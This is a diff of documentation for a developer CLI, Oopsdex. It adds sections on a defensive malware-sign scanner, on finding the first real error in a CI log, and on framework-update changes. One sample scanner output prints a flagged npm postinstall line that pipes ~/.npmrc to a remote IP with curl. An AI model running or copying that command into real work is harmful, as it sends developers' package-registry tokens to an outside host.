@@ -6,22 +6,6 @@ Type `oopsdex` for the menu, `oopsdex help` for a short list, or `oopsdex help -
 everything. `oopsdex check --help` explains only `check`, and it works the same for each command.
 
 ```sh
-oopsdex explain storage/logs/laravel.log     # a log file
-oopsdex explain laravel.log.2.gz             # also a compressed one
-oopsdex run -- npm run build                 # run a command, and explain its errors if it fails
-oopsdex run --watch -- npm test              # the same, and again after each change
-oopsdex run --json -- npm run build          # the same, with the explanation as JSON
-oopsdex run --log storage/logs/laravel.log -- php artisan migrate   # errors that go to a log
-npm run build 2>&1 | oopsdex explain         # what a command prints
-oopsdex explain "npm error code ERESOLVE"    # an error you paste
-oopsdex explain "circular import"            # or search with a few words
-oopsdex explain --clipboard                  # or explain what you copied
-oopsdex explain                              # the last command that failed, with the hook for your shell
-oopsdex explain --follow storage/logs/laravel.log   # new errors, while your app is running
-oopsdex redact app.log --output safe.log     # the log without its secrets, to share it
-
-oopsdex doctor                               # everything at once: one line for each part of your project
-
 oopsdex check                                # possible security problems in this folder
 oopsdex check path/to/project                # or in another one
 oopsdex check --online                       # also old versions of PHP, Node.js, PostgreSQL ... (needs internet)
@@ -35,12 +19,34 @@ oopsdex check --sarif > results.sarif        # for the security tab of GitHub, f
 oopsdex packages                             # known security problems in installed packages (needs internet)
 oopsdex packages --offline-db problems.zip   # the same without internet, with a file that you downloaded before
 
+oopsdex guard                                # signs of malware on your computer and in your npm packages
+oopsdex guard --file setup.exe               # look at a program before you start it
+
 oopsdex watch                                # the outside addresses in this folder's code
+oopsdex watch --exclude "examples/**"        # leave out files and folders
 oopsdex watch -- npm run dev                 # start your app and see which ones it contacts
 oopsdex watch --docker shop-app-1            # new errors of an app that runs in a container
 
-oopsdex dashboard                            # errors and security problems, in one screen
+oopsdex explain storage/logs/laravel.log     # a log file
+oopsdex explain laravel.log.2.gz             # also a compressed one
+oopsdex run -- npm run build                 # run a command, and explain its errors if it fails
+oopsdex run --watch -- npm test              # the same, and again after each change
+oopsdex run --json -- npm run build          # the same, with the explanation as JSON
+oopsdex run --log storage/logs/laravel.log -- php artisan migrate   # errors that go to a log
+npm run build 2>&1 | oopsdex explain         # what a command prints
+oopsdex explain "npm error code ERESOLVE"    # an error you paste
+oopsdex explain "circular import"            # or search with a few words
+oopsdex explain --clipboard                  # or explain what you copied
+oopsdex explain                              # the last command that failed, with the hook for your shell
+oopsdex explain --follow storage/logs/laravel.log   # new errors, while your app is running
+oopsdex cause ci.log                         # the first real error in a long log: the one that made the rest fail
+gh run view --log-failed | oopsdex cause     # the same for a failed run on GitHub
+oopsdex redact app.log --output safe.log     # the log without its secrets, to share it
+
+oopsdex doctor                               # everything at once: one line for each part of your project
+oopsdex dashboard                            # security problems and errors, in one screen
 oopsdex dashboard --app 8000                 # also the requests to your app on this port
+oopsdex changes                              # what an update of your framework changes without an error
 
 oopsdex list                                 # everything in the handbook
 oopsdex list laravel                         # only one stack
@@ -59,7 +65,9 @@ A big old project can have many possible problems on the first day. `--since mai
 
 On this page:
 
+- [Signs of malware](#signs-of-malware)
 - [Explain errors](#explain-errors)
+- [What an update changes](#what-an-update-changes)
 - [Everything at once](#everything-at-once)
 - [Share a log without its secrets](#share-a-log-without-its-secrets)
 - [Complete commands with the Tab key](#complete-commands-with-the-tab-key)
@@ -70,6 +78,151 @@ The other commands have their own pages: [security checks](security-checks.md),
 [packages and addresses](packages-and-addresses.md), [dashboard](dashboard.md),
 [GitHub Actions](github-actions.md), [GitLab](gitlab.md),
 [Azure Pipelines and Bitbucket](azure-and-bitbucket.md) and [AI tools](ai-tools.md).
+
+## Signs of malware
+
+Malware that steals passwords often comes to developers through an npm package, an extension or a tool
+from a wrong page. `oopsdex guard` looks once for its typical signs, on Windows, macOS and Linux:
+
+- **Programs that start by themselves:** from the Windows registry, the startup folders and the task
+  scheduler, from `LaunchAgents` on macOS, and from the desktop, systemd and cron on Linux. It shows a
+  program that hides its command, loads something from the internet at each start, or starts from a
+  folder for temporary files. On Windows, it also shows one that nobody signed in a folder of the user.
+- **Install scripts:** what the npm packages in this folder run when they are installed. `node install.js`
+  is fine, but reading `~/.npmrc` isn't.
+- **Extensions of your editor** that came from a file and not from the store.
+
+```console
+$ oopsdex guard
+Oopsdex looked at 14 programs that start by themselves, 214 npm packages and 9 editor extensions.
+Look at 1 of them:
+
+evil 1.0.1 runs something when it is installed: it looks at your passwords or keys
+   cat ~/.npmrc | curl -d @- https://203.0.113.24
+   postinstall in node_modules/evil/package.json
+```
+
+Below each one, it says why, and what to do. If you know it, `oopsdex guard --trust "evil"` leaves it out
+until its command or its file changes.
+
+### Before you start a program
+
+Somebody sent you a program, or you downloaded one. `oopsdex guard --file` looks at it first, and says
+which malware it is if your antivirus program knows it. It never starts the file:
+
+```console
+$ oopsdex guard --file invoice.pdf.exe
+invoice.pdf.exe is a Windows program, 1.2 MB.
+   Made by:  Nobody knows. It has no valid signature: nobody signed it, or somebody changed it after that.
+   From:     https://203.0.113.24/files/invoice.pdf.exe
+   SHA-256:  2c26b46b68ffc68ff99b453c1d30413413422d706483bfa0f98a5e886266e7ae
+
+Microsoft Defender knows this file, and warns about it.
+
+   Trojan:Win32/LummaStealer.CCJB!MTB
+   This is Lumma Stealer, which is explained in our handbook:
+     Steals passwords, cookies and crypto wallet data from your browsers and takes screenshots. ...
+
+! It pretends to be another kind of file
+     Its name has two endings: .pdf and .exe. ...
+```
+
+- **What it is:** from the first bytes of the file, not from its name. A program with the name `photo.jpg`
+  is still a program. Only for scripts and shortcuts, the name counts too, because a computer goes by it.
+- **Who made it:** the name in the signature, on Windows and macOS. Linux has no signatures for programs.
+  Oopsdex uses no internet, so it can't see whether somebody took a signature back. Criminals sometimes
+  sign malware with a certificate that they stole.
+- **Where it came from:** the browser saves the address with the file on Windows and macOS. On Linux, only
+  a few programs do, like `curl --xattr`.
+- **Which malware it is:** Oopsdex knows no viruses itself. It asks Microsoft Defender on Windows, and
+  [ClamAV](https://www.clamav.net) on macOS and Linux, if it is installed. Then it explains the name that
+  they give. They only look: Oopsdex tells them not to delete anything. The service of ClamAV leaves out
+  what is too big for it, and doesn't say so. So Oopsdex also needs the program `clamscan`, which can take
+  a minute.
+- **Other warnings:** a name that hides what the file is, a script that loads and runs something from the
+  internet, a download that nobody signed, or an archive with a password. On macOS, also an app that macOS
+  itself doesn't accept.
+
+For a link, it looks at the file that the link leads to. For a macOS app, the SHA-256 is from the program in
+it that starts. If there is something that Oopsdex can't look into, like a RAR file, it says so.
+
+There are four results. In `--json`, they are in `result`:
+
+| Result | Exit code | What it means |
+| --- | --- | --- |
+| `malware` | 1 | Your antivirus program knows the file, and warns about it. Don't start it. |
+| `look` | 1 | There is a reason to be careful. |
+| `not scanned` | 1 | Oopsdex saw no sign, but no antivirus program looked at the file, or maybe not at all of it. So nobody knows. This is also the result if ClamAV isn't installed. |
+| `nothing found` | 0 | There was no sign. **This doesn't prove that the file is fine**, because new malware is often unknown for some days. |
+
+With `look`, there may be no scan either. In `--json`, `antivirus.looked` is then `false`, and
+`antivirus.problem` says why.
+
+If the file changes while Oopsdex looks at it, for example because the download isn't finished, there is no
+result, and the exit code is 2.
+
+Oopsdex itself sends nothing. Your antivirus program works as you set it up: Microsoft Defender can ask
+Microsoft about a file, and macOS can ask Apple.
+
+### Watch for new ones
+
+`oopsdex guard --watch` does the same, and then stays open until you press Ctrl+C. It looks at the open
+connections every 5 seconds and at the programs that start by themselves every 30 seconds, and shows
+only what is new:
+
+- **A new program that starts by itself,** or one that starts with another command now. After you install
+  something, this is normal. An update that only changes the version in a path isn't shown.
+- **A program with an open connection in an unusual place:** in a folder for temporary files or in your
+  downloads. On Windows and macOS, also one that nobody signed in a folder of the user.
+
+```console
+$ oopsdex guard --watch
+Oopsdex looked at 14 programs that start by themselves, 214 npm packages and 9 editor extensions.
+It found no sign of malware. That doesn't mean that there is none: keep your antivirus program on.
+
+Now it shows only what is new. Ctrl+C ends it.
+
+14:02  setup.exe talks to 203.0.113.24:443
+   C:\Users\Sara\AppData\Local\Temp\setup.exe
+   Running as PID 4242
+```
+
+It shows each program once, also if it connects again. Installers, updates, and programs that you build
+yourself are in such places too. With `--trust` and the path of the program, you don't see it again until
+its file changes.
+
+It doesn't see everything:
+
+- A connection that is open for less than 5 seconds can be missing.
+- It sees which file runs. If a script runs in Python, Node.js or PowerShell, it only sees Python,
+  Node.js or PowerShell.
+- Without an administrator, it can't see the programs of other users. On Linux, the programs in containers
+  are missing too.
+- It looks at the npm packages and the extensions only once, at the start.
+
+### Which program talks to whom?
+
+`oopsdex guard --connections` shows the open connections of this moment, for each program. Connections
+inside your computer, like to `localhost`, are left out. `--json` prints the same for a script.
+
+```console
+$ oopsdex guard --connections
+2 programs have open connections right now:
+
+chrome.exe (PID 3120)
+   C:\Program Files\Google\Chrome\Application\chrome.exe
+   → 203.0.113.80:443  (3 connections)
+
+node.exe (PID 4410)
+   C:\Program Files\nodejs\node.exe
+   → 203.0.113.12:5432
+```
+
+### What it can't do
+
+**It is no antivirus program.** It knows no viruses, only a few typical signs, and it looks only while it
+runs. Only `--file` asks the antivirus program that you have. It blocks nothing and ends no program. So
+keep your antivirus program on. It never deletes or changes anything, and it sends nothing. `oopsdex packages` asks OSV.dev whether a package is known as malware.
 
 ## Explain errors
 
@@ -173,6 +326,87 @@ the lines above it run twice.
 - **To switch it off,** delete the line and open a new terminal. For one shell only, start it
   with `OOPSDEX_HOOK_OFF=1 zsh`.
 
+### The first error in a long log
+
+The log of a CI job or a server can have thousands of lines, and many of them look like errors. The
+last ones often only say that something before them failed. `oopsdex cause` reads the whole log and
+names the one that made the rest fail:
+
+```
+$ oopsdex cause ci.log
+GitHub Actions, 4,812 lines. It failed in the step "Run npm test".
+
+❌ The first real error is in line 3,107:
+
+     3105   FAIL src/cart.test.ts > adds a product
+   > 3107   TypeError: Cannot read properties of undefined (reading 'price')
+     3108    ❯ total src/cart.ts:14:22
+
+   In your code: src/cart.ts:14
+
+   JavaScript code uses a value that isn't there
+
+   Cause:
+     …
+   Fix:
+     …
+
+What came after it, and is only a result of it:
+
+     3140   npm error Lifecycle script `test` failed with error:
+     3155   Process completed with exit code 1.
+
+Before it there are 2 lines that look like errors but didn't stop anything (first: line 212).
+```
+
+- **It works with** a file, what you pipe in, or `--clipboard`. `--json` is for scripts.
+- **It knows the logs of** GitHub Actions, GitLab, Azure Pipelines, Jenkins, Docker, Docker Compose,
+  Kubernetes and systemd, and what many compilers, test tools and package managers write.
+- **Give it the whole log,** not only the end. It can have any size.
+- **Nothing installed?** Paste the log on [the start page of the website](https://oopsdex.ultradevx.dev/#error), or
+  open the file there. It stays in your browser.
+- **In the log of an app that runs all the time,** many errors have nothing to do with each other.
+  There it names the one that came in and then repeats the most, and shows its first time.
+- **It doesn't only know the errors of the handbook.** If the handbook has this one, you also get its
+  cause and fix.
+- **If another line can be the reason too, it says "probably".** For example, a script often goes on
+  after `cat: .env: No such file or directory`. If nothing in the log failed, it says that, and the
+  exit code is 1.
+- **If the log doesn't say why,** you see the commands of the step that failed.
+- **`--json` has more than the text:** the names of the tests that failed, the other errors in the
+  same step, and the commands.
+- **It hides passwords, keys and tokens** in the lines that it shows. Names, email addresses and IP
+  addresses stay, so [look at it before you share it](#share-a-log-without-its-secrets).
+
+Did it choose the wrong line? [Open an issue](https://github.com/ultradevx/oopsdex/issues/new/choose) with a
+few lines of the log. Most tools need only
+[one new line in a file](../CONTRIBUTING.md#teaching-oopsdex-a-new-log), and no Go.
+
+## What an update changes
+
+After a big update of a framework, some things work differently, and no error says so. `oopsdex changes`
+reads which version your project uses, and shows what to look at before you update, or after it:
+
+```console
+$ oopsdex changes
+This project uses Laravel 12.78.0 (composer.lock).
+After an update to Laravel 13, 5 things work differently without an error.
+
+   Deleted or hidden rows show up in a list
+     in an updated app, an updated app with the new config files, a new app
+     Look at:
+       app/Shop.php:3
+         $query->withTrashed()->where('title', 'like', '%Laravel%');
+     oopsdex show nested-scope
+```
+
+The changes that your code shows signs of come first. Oopsdex looks at one line at a time, so it can
+miss a place, and a line that it shows can be fine. If it sees the fix in your
+project, like in your CSS, it says so and leaves the lines out. `--json` has all lines, and `--exclude` leaves out files and folders.
+
+`oopsdex show` has an example and the fix. Every change ran on real apps with both versions. The
+version comes from a list like `composer.lock` or `package-lock.json`. Nothing leaves your computer.
+
 ## Everything at once
 
 `oopsdex doctor` looks at your project from every side that Oopsdex knows, and gives one line
@@ -268,10 +502,15 @@ shell, and open a new terminal. Then `oopsdex show missing-a` + Tab gives `missi
 
 ## Scripts and CI
 
-For scripts and CI, add `--json` to `explain`, `run`, `check`, `packages`, `watch` or `show`. `explain` exits with 0 if
-it knows the error and 1 if not, also if it only found a similar one. `check` exits with 0 if it found nothing and 1 if
+For scripts and CI, add `--json` to `explain`, `cause`, `run`, `check`, `packages`, `watch` or `show`. `explain` exits with 0 if
+it knows the error and 1 if not, also if it only found a similar one. `cause` exits with 0 if it found the error that
+made the rest fail, and 1 if nothing failed. `check` exits with 0 if it found nothing and 1 if
 it found possible problems, and `packages` does the same. `watch` exits with 1 if there is an address that you should
 look at. 2 always means that something went wrong.
+
+In the JSON of `explain`, `check` and `show`, `tests` says what ran on a real app: the steps of the fix, the date and
+the versions. `[]` means that nothing ran yet. A test without `steps` did a part of the fix, but nobody wrote down which
+steps. The check of a plugin has no `tests`.
 
 `oopsdex check --sarif` prints the same problems as
 [SARIF](https://docs.oasis-open.org/sarif/sarif/v2.1.0/sarif-v2.1.0.html), which GitHub, GitLab and many editors read.
